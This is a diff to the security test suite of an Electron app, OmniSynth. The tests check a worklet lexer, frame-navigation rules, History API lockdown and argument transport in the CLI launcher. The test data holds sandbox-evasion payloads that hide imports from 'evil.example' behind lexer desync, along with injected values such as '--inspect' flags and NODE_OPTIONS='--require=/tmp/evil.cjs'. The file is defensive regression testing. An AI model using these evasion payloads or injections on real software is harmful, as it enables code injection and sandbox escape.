@@ -16,6 +16,7 @@ import {
   classifyDesktopHttpsRequest,
   computeInlineAttachmentBytes,
   createPinnedHttpsBudget,
+  extractBundledCliArgs,
   fetchPinnedPublicHttps,
   FileTooLargeError,
   isAllowedBridgeHost,
@@ -69,6 +70,7 @@ import {
 import {
   BLOCKED_NAVIGATOR_GETTERS,
   DEFAULT_BLOCKED_GLOBALS,
+  installUntrustedFrameSandbox,
   isBlockedSandboxTag,
   WORKLET_LOCKDOWN_PRELUDE,
 } from "../../shared/frame-sandbox.ts";
@@ -3751,8 +3753,8 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
   };
 
   // 1. Worklet ASI-terminated statements (`debugger`, `break`, `continue`, labeled `break`/`continue`,
-  //    `import "..."`, `import/export ... from "..."`) before a newline + RegExp literal must NOT desync
-  //    into division and hide dynamic `import()` or static `import` statements.
+  //    `let`/`var`/`export let`/`export var` uninitialized bindings, `import "..."`, `import/export ... from "..."`)
+  //    before a newline + RegExp literal must NOT desync into division and hide dynamic `import()` or static `import`.
   {
     const dynPayloads = [
       `debugger\n/'/; import("data:text/javascript,evil"); //'`,
@@ -3760,6 +3762,15 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
       `for (;;) { continue\n/'/; import("data:text/javascript,evil"); //' }`,
       `L: for (;;) { break L\n/'/; import("data:text/javascript,evil"); //' }`,
       `L: for (;;) { continue L\n/'/; import("data:text/javascript,evil"); //' }`,
+      `let x\n/'/; import("data:text/javascript,evil"); //'`,
+      `let x, y\n/'/; import("data:text/javascript,evil"); //'`,
+      `var a = 1, b\n/'/; import("data:text/javascript,evil"); //'`,
+      `export let z\n/'/; import("data:text/javascript,evil"); //'`,
+      `export var w = 1, v\n/'/; import("data:text/javascript,evil"); //'`,
+      `const init = 1\nlet x\n/'/; import("data:text/javascript,evil"); //'`,
+      `let { a } = { a: 1 }, b\n/'/; import("data:text/javascript,evil"); //'`,
+      `let [a] = [1], b\n/'/; import("data:text/javascript,evil"); //'`,
+      `function f() { let x\n/'/; import("data:text/javascript,evil"); //' }`,
       `import "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
       `import x from "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
       `export * from "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
@@ -3771,6 +3782,10 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
       `import defer * as ns from "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
       `import source mod from "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
       `import source from "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
+      // Division after initialized `let`/`var` or arrow-function initializer must stay division so dynamic `import()` is caught.
+      `let a = 1\n/ import("data:text/javascript,evil") / 1`,
+      `let a = () => {}\nbar, baz\n/ import("data:text/javascript,evil") / 1`,
+      `const o = { let: 4 }; o.let\n/ import("data:text/javascript,evil") / 1`,
       // Semicolon-less `export { a }` followed by unrelated top-level tokens (or same-line division after string)
       // must lex `/` as division so dynamic `import()` is never swallowed.
       `const a = 1; const from = 1;\nexport { a }\n"sep"\nfrom\n"s" / import("data:text/javascript,evil") / 1`,
@@ -3787,6 +3802,9 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
     const staticPayloads = [
       `debugger\n/'/; import "https://evil.example/a.js"; //'`,
       `L: for (;;) { break L\n/'/; }\nimport "https://evil.example/b.js"; //'`,
+      `let x\n/'/; import "https://evil.example/l1.js"; //'`,
+      `export let z\n/'/; import "https://evil.example/l2.js"; //'`,
+      `let a, b\n/[(]/\nimport "https://evil.example/l3.js";`,
       `import "./safe.js"\n/'/; import "https://evil.example/c.js"; //'`,
       `import { a }\nfrom "./safe.js"\n/[(]/\nimport "https://evil.example/d.js";`,
     ];
@@ -3798,13 +3816,16 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
       );
     }
 
-    // Valid `import defer *` / `import source` declarations followed by a newline RegExp containing
-    // `import("x.js")` must tokenize the RegExp as a regex literal (not division) and succeed.
+    // Valid `import defer *` / `import source` / `let` declarations followed by a newline RegExp containing
+    // `import("x.js")`, plus legitimate multiline division, must succeed.
     for (const src of [
       `import defer * as ns from "./safe.js"\n/import("x.js")/.test("ok");`,
       `import source mod from "./safe.js"\n/import("x.js")/.test("ok");`,
       `import source from "./safe.js"\n/import("x.js")/.test("ok");`,
+      `let x\n/import("x.js")/.test("ok");`,
       `export {}\nfrom\n"a" / 2;`,
+      `const x = a\n  / b; // don't fail on valid multiline division`,
+      `const x = a\n  / b / c;`,
     ]) {
       const specs = extractWorkletModuleSpecifiers(src);
       assert.ok(specs.length <= 1, `unexpected specifiers for ${JSON.stringify(src)}: ${JSON.stringify(specs)}`);
@@ -4066,12 +4087,190 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
     );
   }
 
-  // 6. CLI initScript includes Pass 22 Range delete/extract/surround & C0 stripping guards.
+  // 6. CLI initScript includes Pass 22 Range/Selection delete/extract/surround & C0 stripping guards.
   {
     const initSrc = initScript(42);
     assert.match(initSrc, /deleteContents/);
     assert.match(initSrc, /extractContents/);
     assert.match(initSrc, /surroundContents/);
+    assert.match(initSrc, /deleteFromDocument/);
     assert.match(initSrc, /0x1f/);
+  }
+});
+
+test("subframe navigation policy blocks already-committed same-origin paths after replaceState and sandbox disables History APIs", () => {
+  const bridgeOrigin = "http://127.0.0.1:41234";
+  const appIndexUrl = "file:///Applications/OmniSynth.app/Contents/Resources/app.asar/dist/index.html";
+  const strudelUrl = `${bridgeOrigin}/strudel/index.html`;
+  const hydraUrl = `${bridgeOrigin}/hydra/index.html`;
+  const rewrittenUrl = `${bridgeOrigin}/x`;
+
+  // Initial uncommitted subframes ("" or "about:blank") and main-frame-initiated creation remain allowed.
+  for (const initialFrameUrl of ["", "about:blank", appIndexUrl]) {
+    assert.equal(
+      isAllowedDesktopFrameNavigation({ url: strudelUrl, isMainFrame: false, frameUrl: initialFrameUrl, parentFrameUrl: appIndexUrl, appIndexUrl, bridgeOrigin }),
+      true,
+      `initial navigation from ${JSON.stringify(initialFrameUrl)} to /strudel/ must be allowed`,
+    );
+    assert.equal(
+      isAllowedDesktopFrameNavigation({ url: hydraUrl, isMainFrame: false, frameUrl: initialFrameUrl, parentFrameUrl: appIndexUrl, appIndexUrl, bridgeOrigin }),
+      true,
+      `initial navigation from ${JSON.stringify(initialFrameUrl)} to /hydra/ must be allowed`,
+    );
+    assert.equal(
+      isBlockedDesktopSessionRequest({ url: strudelUrl, method: "GET", resourceType: "subFrame", frameUrl: initialFrameUrl, parentFrameUrl: appIndexUrl, appIndexUrl, bridgeOrigin }),
+      false,
+      `initial subFrame request from ${JSON.stringify(initialFrameUrl)} to /strudel/ must be allowed`,
+    );
+  }
+
+  // Any already-committed subframe URL — including a same-origin path outside /strudel/ or /hydra/
+  // (e.g. after history.replaceState(null, "", "/x")) — must be rejected from navigating anywhere.
+  for (const committedFrameUrl of [strudelUrl, hydraUrl, rewrittenUrl, `${bridgeOrigin}/strudel`, "data:text/html,x", "https://evil.example/"]) {
+    assert.equal(
+      isAllowedDesktopFrameNavigation({ url: hydraUrl, isMainFrame: false, frameUrl: committedFrameUrl, parentFrameUrl: appIndexUrl, appIndexUrl, bridgeOrigin }),
+      false,
+      `will-frame-navigate must block ${committedFrameUrl} -> /hydra/`,
+    );
+    assert.equal(
+      isAllowedDesktopFrameNavigation({ url: strudelUrl, isMainFrame: false, frameUrl: committedFrameUrl, parentFrameUrl: appIndexUrl, appIndexUrl, bridgeOrigin }),
+      false,
+      `will-frame-navigate must block ${committedFrameUrl} -> /strudel/`,
+    );
+    assert.equal(
+      isBlockedDesktopSessionRequest({ url: hydraUrl, method: "GET", resourceType: "subFrame", frameUrl: committedFrameUrl, parentFrameUrl: appIndexUrl, appIndexUrl, bridgeOrigin }),
+      true,
+      `onBeforeRequest must block subFrame ${committedFrameUrl} -> /hydra/`,
+    );
+    assert.equal(
+      isBlockedDesktopSessionRequest({ url: strudelUrl, method: "GET", resourceType: "subFrame", frameUrl: committedFrameUrl, parentFrameUrl: appIndexUrl, appIndexUrl, bridgeOrigin }),
+      true,
+      `onBeforeRequest must block subFrame ${committedFrameUrl} -> /strudel/`,
+    );
+  }
+
+  // Defense in depth: installUntrustedFrameSandbox disables History.prototype.{pushState,replaceState,go,back,forward}.
+  class FakeHistory {
+    pushState() {}
+    replaceState() {}
+    go() {}
+    back() {}
+    forward() {}
+  }
+  const prevHistory = (globalThis as Record<string, unknown>).History;
+  try {
+    Object.defineProperty(globalThis, "History", { value: FakeHistory, configurable: true, writable: true });
+    installUntrustedFrameSandbox({ label: "test frame" });
+    const h = new FakeHistory();
+    for (const m of ["pushState", "replaceState", "go", "back", "forward"] as const) {
+      assert.throws(() => (h[m] as () => void)(), /disabled in test frame/);
+      const desc = Object.getOwnPropertyDescriptor(FakeHistory.prototype, m);
+      assert.ok(desc && desc.configurable === false && desc.writable === false, `History.prototype.${m} must be locked`);
+    }
+  } finally {
+    if (prevHistory === undefined) delete (globalThis as Record<string, unknown>).History;
+    else Object.defineProperty(globalThis, "History", { value: prevHistory, configurable: true, writable: true });
+  }
+
+  // CLI render-host initScript() also disables History.prototype.{pushState,replaceState,go,back,forward}.
+  const initSrc = initScript(1);
+  for (const m of ["pushState", "replaceState", "go", "back", "forward"]) {
+    assert.match(initSrc, new RegExp(`lockDisabledMethod\\(History\\.prototype,\\s*"${m}"`));
+  }
+});
+
+test("bundled CLI launcher passes user args via env transport (preventing Electron/V8 flag injection) and strips OMNISYNTH_QA_PORT", () => {
+  // 1. Unit tests for extractBundledCliArgs.
+  const envTransport: NodeJS.ProcessEnv = {
+    OMNISYNTH_CLI_ARGC: "3",
+    OMNISYNTH_CLI_ARG_0: "compose",
+    OMNISYNTH_CLI_ARG_1: "--brief",
+    OMNISYNTH_CLI_ARG_2: "--inspect=127.0.0.1:0",
+    OMNISYNTH_CLI_ARG_99: "stale-extra",
+    KEEP_ME: "yes",
+  };
+  assert.deepEqual(
+    extractBundledCliArgs(["OmniSynth", "--omnisynth-cli"], envTransport),
+    ["compose", "--brief", "--inspect=127.0.0.1:0"],
+  );
+  assert.equal(Object.hasOwn(envTransport, "OMNISYNTH_CLI_ARGC"), false);
+  assert.equal(Object.hasOwn(envTransport, "OMNISYNTH_CLI_ARG_0"), false);
+  assert.equal(Object.hasOwn(envTransport, "OMNISYNTH_CLI_ARG_99"), false);
+  assert.equal(envTransport.KEEP_ME, "yes");
+
+  // Zero-arg invocation via env transport returns [] and ignores any extra argv.
+  const emptyEnv: NodeJS.ProcessEnv = { OMNISYNTH_CLI_ARGC: "0" };
+  assert.deepEqual(extractBundledCliArgs(["OmniSynth", "--omnisynth-cli", "--ignored"], emptyEnv), []);
+
+  // Malformed OMNISYNTH_CLI_ARGC fails closed without executing injected argv.
+  const malformedEnv: NodeJS.ProcessEnv = { OMNISYNTH_CLI_ARGC: "abc", OMNISYNTH_CLI_ARG_0: "x" };
+  assert.deepEqual(extractBundledCliArgs(["OmniSynth", "--omnisynth-cli", "--version"], malformedEnv), []);
+  assert.equal(Object.hasOwn(malformedEnv, "OMNISYNTH_CLI_ARGC"), false);
+
+  // Direct appBinary invocation without env transport preserves trailing argv fallback (used by verify-macos.mjs).
+  const directEnv: NodeJS.ProcessEnv = { OMNISYNTH_CLI_ARG_0: "stale" };
+  assert.deepEqual(extractBundledCliArgs(["OmniSynth", "--omnisynth-cli", "--version"], directEnv), ["--version"]);
+  assert.equal(Object.hasOwn(directEnv, "OMNISYNTH_CLI_ARG_0"), false);
+
+  // Enforces MAX_CLI_ARGS (4096) cap on both env transport and trailing argv fallback while scrubbing all transport keys.
+  const hugeEnv: NodeJS.ProcessEnv = { OMNISYNTH_CLI_ARGC: "5000" };
+  for (let i = 0; i < 4200; i++) hugeEnv[`OMNISYNTH_CLI_ARG_${i}`] = `a${i}`;
+  assert.throws(() => extractBundledCliArgs(["OmniSynth", "--omnisynth-cli"], hugeEnv), RangeError);
+  assert.equal(Object.keys(hugeEnv).some((k) => k.startsWith("OMNISYNTH_CLI_ARG")), false);
+  const hugeArgv = ["OmniSynth", "--omnisynth-cli", ...Array.from({ length: 4200 }, (_, i) => `v${i}`)];
+  assert.throws(() => extractBundledCliArgs(hugeArgv, {}), RangeError);
+
+  // 2. End-to-end execution of build/bin/omnisynth with a stub MacOS/OmniSynth binary.
+  if (process.platform === "darwin" || process.platform === "linux") {
+    const root = mkdtempSync(join(tmpdir(), "omnisynth-launcher-"));
+    try {
+      const binDir = join(root, "Contents", "Resources", "bin");
+      const macosDir = join(root, "Contents", "MacOS");
+      mkdirSync(binDir, { recursive: true });
+      mkdirSync(macosDir, { recursive: true });
+      const launcherCopy = join(binDir, "omnisynth");
+      const stubBinary = join(macosDir, "OmniSynth");
+      const launcherSrc = readRegularFileBounded(join(process.cwd(), "build", "bin", "omnisynth"), 64 * 1024);
+      writeFileSync(launcherCopy, launcherSrc);
+      chmodSync(launcherCopy, 0o755);
+      writeFileSync(
+        stubBinary,
+        `#!/bin/sh
+printf 'ARGV=%s\\n' "$*"
+printf 'QA=%s\\n' "\${OMNISYNTH_QA_PORT:-}"
+printf 'RUN_AS_NODE=%s\\n' "\${ELECTRON_RUN_AS_NODE:-}"
+printf 'NODE_OPTS=%s\\n' "\${NODE_OPTIONS:-}"
+printf 'ARGC=%s\\n' "\${OMNISYNTH_CLI_ARGC:-}"
+printf 'ARG0=%s\\n' "\${OMNISYNTH_CLI_ARG_0:-}"
+printf 'ARG1=%s\\n' "\${OMNISYNTH_CLI_ARG_1:-}"
+printf 'ARG2=%s\\n' "\${OMNISYNTH_CLI_ARG_2:-}"
+`,
+      );
+      chmodSync(stubBinary, 0o755);
+      const out = execFileSync(
+        launcherCopy,
+        ["--brief", "--inspect=127.0.0.1:0", "line1\n--remote-debugging-port=0"],
+        {
+          encoding: "utf8",
+          env: {
+            PATH: "/usr/bin:/bin",
+            HOME: root,
+            OMNISYNTH_QA_PORT: "9222",
+            ELECTRON_RUN_AS_NODE: "1",
+            NODE_OPTIONS: "--require=/tmp/evil.cjs",
+          },
+        },
+      );
+      assert.match(out, /^ARGV=--omnisynth-cli$/m, "Electron argv must only contain --omnisynth-cli");
+      assert.match(out, /^QA=$/m, "launcher must unset OMNISYNTH_QA_PORT");
+      assert.match(out, /^RUN_AS_NODE=$/m, "launcher must unset ELECTRON_RUN_AS_NODE");
+      assert.match(out, /^NODE_OPTS=$/m, "launcher must unset NODE_OPTIONS");
+      assert.match(out, /^ARGC=3$/m);
+      assert.match(out, /^ARG0=--brief$/m);
+      assert.match(out, /^ARG1=--inspect=127\.0\.0\.1:0$/m);
+      assert.match(out, /^ARG2=line1\n--remote-debugging-port=0$/m);
+    } finally {
+      rmSync(root, { recursive: true, force: true });
+    }
   }
 });
